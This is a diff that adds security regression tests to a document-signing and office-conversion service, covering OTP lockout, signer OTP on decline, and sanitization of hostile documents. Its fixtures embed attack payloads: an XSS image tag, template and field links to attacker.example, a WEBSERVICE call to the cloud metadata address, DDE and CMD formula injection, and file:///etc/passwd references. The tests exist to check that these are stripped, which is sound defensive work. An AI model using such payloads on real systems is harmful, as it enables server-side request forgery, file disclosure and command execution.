@@ -11,13 +11,16 @@ import {
 } from '@paperflow/sign-core';
 import { createApp } from '../src/app';
 import { signEmail, signRepo, signScheduler, signStorage, signWorkflow } from '../src/routes/sign.route';
-import { sanitizeArchiveEntryName } from '../src/utils/filename';
+import { sanitizeArchiveEntryName, dedupeArchiveEntryName } from '../src/utils/filename';
 import { safeInflateSync } from '../src/utils/zlib-safe';
-import { loadAndValidateSafeZip } from '../src/utils/ooxml-security';
+import { loadAndValidateSafeZip, sanitizeOdfArchive, sanitizeRelationshipsXml, sanitizeRtfBuffer } from '../src/utils/ooxml-security';
+import { BoundedJobStore } from '../src/utils/job-store';
 import { normalizeDocx } from '../src/services/word-to-pdf/normalize-docx';
 import { normalizeXlsx } from '../src/services/excel-to-pdf/normalize-xlsx';
 import { normalizePptx } from '../src/services/powerpoint-to-pdf/normalize-pptx';
+import { convertCsvToXlsxBuffer } from '../src/services/excel-to-pdf/csv-handler';
 import { applyCoverageGuard } from '../src/services/pdf-to-excel/coverage';
+import { sanitizeFormulaInjection } from '../src/services/pdf-to-excel/build';
 
 const SAMPLE_SIG_PNG =
   'data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAQAAAAECAYAAACp8Z5+AAAAD0lEQVQImWNgYGD4z0AEYAQABQAB/S4sKAAAAABJRU5ErkJggg==';
@@ -227,9 +230,10 @@ describe('Security Hardening Regression Suite', () => {
       });
     expect(overwriteAttempt.status).toBe(400);
 
-    // Decline escapes HTML & sanitizes subject
+    // Decline with verified signer OTP succeeds, escapes HTML & sanitizes subject
     const dec = await request(app)
       .post(`/api/v1/sign/t/${tok2}/decline`)
+      .set('x-signer-otp-token', signerOtp2)
       .send({ reason: '<img src=x onerror=alert(1)>' });
     expect(dec.status).toBe(200);
     const declineMail = signEmail.sent.find((m) => m.to === 'alice-otp@example.com' && m.subject.startsWith('Declined:'));
@@ -361,5 +365,121 @@ describe('Security Hardening Regression Suite', () => {
     // Out-of-bounds /ByteRange should throw safely instead of slicing wrong offsets
     const fakeSignedPdf = Buffer.from('%PDF-1.4\n/ByteRange [0 999999999 1000000000 50]\n<AABB>\n%%EOF', 'latin1');
     expect(() => extractPdfSignaturePayload(new Uint8Array(fakeSignedPdf))).toThrow();
+  });
+
+  it('Re-Audit Domain A: preserves sender OTP lockout, blocks code reuse, enforces requireSignerOtp on /decline, and disables query token fallback', async () => {
+    const emailLock = 'lock-bypass@example.com';
+    await request(app).post('/api/v1/sign/sender/verify-start').send({ email: emailLock });
+    for (let i = 0; i < 5; i++) {
+      await request(app).post('/api/v1/sign/sender/verify-confirm').send({ email: emailLock, code: '000000' });
+    }
+    // Calling verify-start while locked must NOT reset lockedUntil
+    const restartWhileLocked = await request(app).post('/api/v1/sign/sender/verify-start').send({ email: emailLock });
+    expect(restartWhileLocked.status).toBe(429);
+    expect(restartWhileLocked.body.error.code).toBe('OTP_LOCKED');
+
+    // Verified OTP 6-digit code cannot be reused twice
+    const s1 = await request(app).post('/api/v1/sign/sender/verify-start').send({ email: 'single-code@example.com' });
+    const c1 = await request(app).post('/api/v1/sign/sender/verify-confirm').send({
+      email: 'single-code@example.com',
+      code: s1.body.data._devOtpCode
+    });
+    expect(c1.status).toBe(200);
+    const c2 = await request(app).post('/api/v1/sign/sender/verify-confirm').send({
+      email: 'single-code@example.com',
+      code: s1.body.data._devOtpCode
+    });
+    expect(c2.status).toBe(401);
+
+    // /decline enforces requireSignerOtp when enabled, and query ?senderToken= is rejected
+    const pdfBuf = await buildSamplePdf();
+    const created = await signWorkflow.createAndSendRequest(
+      pdfBuf,
+      'decline-otp.pdf',
+      {
+        senderName: 'Alice',
+        senderEmail: 'alice-decl@example.com',
+        title: 'Strict Decline',
+        requireSignerOtp: true,
+        signers: [{ id: 's1', name: 'Signer One', email: 's1d@example.com', orderIndex: 0 }],
+        fields: [{ id: 'f1', pageIndex: 0, type: 'signature', xPt: 40, yPt: 40, widthPt: 120, heightPt: 40, signerId: 's1', required: true }]
+      },
+      {},
+      { includeTestLinks: true }
+    );
+    const tok1 = created._issuedTestLinks!.s1.split('/sign/')[1];
+    const declineWithoutOtp = await request(app)
+      .post(`/api/v1/sign/t/${tok1}/decline`)
+      .send({ reason: 'Unauthenticated cancel attempt' });
+    expect(declineWithoutOtp.status).toBe(403);
+    expect(declineWithoutOtp.body.error.code).toBe('SIGNER_OTP_REQUIRED');
+
+    const queryTokenReject = await request(app)
+      .get(`/api/v1/sign/requests/${created.requestId}?senderToken=${created.senderAccessToken}`);
+    expect(queryTokenReject.status).toBe(404);
+  });
+
+  it('Re-Audit Domain B: closes XML/ODF/RTF/formula/zip-dedupe/job-store/route parity bypasses', async () => {
+    const warnings: string[] = [];
+
+    // attachedTemplate with HTTPS must be stripped before https allowlist returns true
+    const rels = sanitizeRelationshipsXml(
+      '<Relationships><Relationship Id="r1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://attacker.example/t.dotm" TargetMode="External"/><Relationship Id="r2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://safe.example/doc" TargetMode="External"/></Relationships>',
+      warnings
+    );
+    expect(rels.xml).not.toContain('attacker.example');
+    expect(rels.xml).toContain('safe.example');
+
+    // Split <w:instrText> runs across elements caught in normalizeDocx
+    const splitDocx = new JSZip();
+    splitDocx.file('[Content_Types].xml', '<Types/>');
+    splitDocx.file(
+      'word/document.xml',
+      '<w:document><w:body><w:p><w:r><w:instrText>INCLUDE</w:instrText></w:r><w:r><w:instrText>PICTURE "https://attacker.example/x"</w:instrText></w:r></w:p></w:body></w:document>'
+    );
+    const cleanSplitDocx = await normalizeDocx(await splitDocx.generateAsync({ type: 'nodebuffer' }), 'split.docx');
+    expect(await (await JSZip.loadAsync(cleanSplitDocx.buffer)).file('word/document.xml')!.async('text')).not.toContain('attacker.example');
+
+    // Calc native DDE(), wrapped external ref, and definedName formulas caught in normalizeXlsx
+    const xZip = new JSZip();
+    xZip.file('[Content_Types].xml', '<Types/>');
+    xZip.file('xl/workbook.xml', "<workbook><definedNames><definedName name='Evil'>=WEBSERVICE(\"http://169.254.169.254/\")</definedName></definedNames><sheets><sheet name='S1' sheetId='1' r:id='rId1'/></sheets></workbook>");
+    xZip.file('xl/_rels/workbook.xml.rels', "<Relationships><Relationship Id='rId1' Type='worksheet' Target='./worksheets/sheet1.xml'/></Relationships>");
+    xZip.file('xl/worksheets/sheet1.xml', "<worksheet><sheetData><row r='1'><c r='A1'><f>DDE(\"soffice\",\"x\",\"y\")</f><v>1</v></c><c r='B1'><f>=1+'[http://evil/a.xlsx]S'!A1</f><v>2</v></c></row></sheetData></worksheet>");
+    const cleanXlsx = await normalizeXlsx(await xZip.generateAsync({ type: 'nodebuffer' }));
+    const reloadedXlsx = await JSZip.loadAsync(cleanXlsx.buffer);
+    expect(await reloadedXlsx.file('xl/workbook.xml')!.async('text')).not.toContain('WEBSERVICE');
+    const s1Xml = await reloadedXlsx.file('xl/worksheets/sheet1.xml')!.async('text');
+    expect(s1Xml).not.toContain('DDE');
+    expect(s1Xml).not.toContain('http://evil');
+
+    // ODF & nested RTF sanitization
+    const odfZip = new JSZip();
+    odfZip.file('content.xml', '<office:document-content><text:dde-connection-decl office:name="x"/><draw:image xl:href="file:///etc/passwd"/></office:document-content>');
+    const cleanOdf = await sanitizeOdfArchive(await odfZip.generateAsync({ type: 'nodebuffer' }), 'doc.ods', warnings);
+    const odfText = await (await JSZip.loadAsync(cleanOdf)).file('content.xml')!.async('text');
+    expect(odfText).not.toContain('dde-connection');
+    expect(odfText).not.toContain('/etc/passwd');
+
+    const cleanRtf = sanitizeRtfBuffer(Buffer.from('{\\rtf1{\\*\\objdata {nested 0011} outer}\\field{\\*\\fldinst INCLUDETEXT "file:///etc/passwd"}}', 'latin1'), warnings).toString('latin1');
+    expect(cleanRtf).not.toContain('objdata');
+    expect(cleanRtf).not.toContain('INCLUDETEXT');
+
+    // Formula injection with leading space/newline & CSV bracket sheet name
+    expect(sanitizeFormulaInjection(' =1+1')).toBe("' =1+1");
+    expect(sanitizeFormulaInjection('\n=CMD|x')).toBe("'\n=CMD|x");
+    const csvRes = await convertCsvToXlsxBuffer(Buffer.from('col1,col2\n =1+1,ok\n'), 'report[1].csv');
+    expect(csvRes.xlsxBuffer.subarray(0, 2).toString('ascii')).toBe('PK');
+
+    // Filename dedupe + BoundedJobStore eviction
+    const used = new Set<string>();
+    expect(dedupeArchiveEntryName('doc.pdf', used, 'pdf')).toBe('doc.pdf');
+    expect(dedupeArchiveEntryName('dir/doc.pdf', used, 'pdf')).toBe('doc_2.pdf');
+
+    const bounded = new BoundedJobStore<{ id: string; expiresAt: number }>(2, 100);
+    bounded.set('j1', { id: 'j1', expiresAt: Date.now() + 60000 }, 60);
+    bounded.set('j2', { id: 'j2', expiresAt: Date.now() + 60000 }, 60);
+    expect(bounded.has('j1')).toBe(false);
+    expect(bounded.has('j2')).toBe(true);
   });
 });
